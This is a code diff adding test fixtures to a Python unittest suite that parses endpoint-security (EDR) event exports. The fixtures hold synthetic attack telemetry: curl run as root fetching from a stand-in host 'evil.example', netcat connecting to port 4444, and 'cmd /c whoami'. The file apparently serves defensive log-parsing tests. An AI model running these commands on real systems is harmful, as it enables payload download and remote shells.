@@ -57,6 +57,26 @@ GIVEN = {
 }
 
 
+def endpoint_exports():
+    """Each EDR's own form of an event, and a Windows event as each tool exports it"""
+    from test_endpoint_edr_exports import ACTS, MAC
+    from test_endpoint_windows_exports import EVENTS, EveryTool
+    for row in [a[1] for a in ACTS] + MAC + FLOWS:
+        yield str(row)[:90], lines([row] * 3)
+    yield "every EDR in one file", lines([a[1] for a in ACTS] + MAC)
+    for form in EveryTool.FORMS:
+        yield form.__name__, form(EVENTS)
+
+
+FLOWS = [
+    {"node_name": "n1", "time": "2026-05-02T02:55:56Z", "node_labels": {"id": "0" * 32}, "process_exec": {
+        "process": {"binary": "/usr/bin/curl", "arguments": "http://evil.example/a", "uid": 0, "cwd": "/tmp"}, "parent": {"binary": "/bin/sh", "arguments": "-c x"}}},
+    {"node_name": "n1", "time": "2026-05-02T02:55:56Z", "process_connect": {"process": {"binary": "/usr/bin/nc", "uid": 1000}, "destination_ip": "198.51.100.7", "destination_port": 4444}},
+    {"fv": "nvzFlow_v3", "fst": "1777690556", "da": "198.51.100.7", "dp": "443", "sa": "10.0.0.4", "pn": "powershell.exe", "pa": "alice", "liuida": "ws01", "pr": "6"},
+    {"meta_hostname": "ws01", "path": "C:\\Windows\\System32\\cmd.exe", "cmdline": "cmd /c whoami", "username": "alice", "calendar_time": "2026-05-02 02:55:56"},
+]
+
+
 def halves(text):
     ls = text.splitlines(True)
     return [text] if len(ls) < 4 else ["".join(ls[:len(ls) // 2]), "".join(ls[len(ls) // 2:])]
@@ -97,6 +117,11 @@ class Piece(unittest.TestCase):
             for o in ({}, {"window": WINDOW}, {"quiet": True}, {"where": {"host": "H1", "user": None}, "about": "logs/x.json "}):
                 with self.subTest(name, **o):
                     self.same(halves(text), **o)
+
+    def test_every_endpoint_export(self):
+        for name, text in endpoint_exports():
+            with self.subTest(name):
+                self.same([text])
 
     def test_rows_of_the_file_readers(self):
         for name, rows in GIVEN.items():
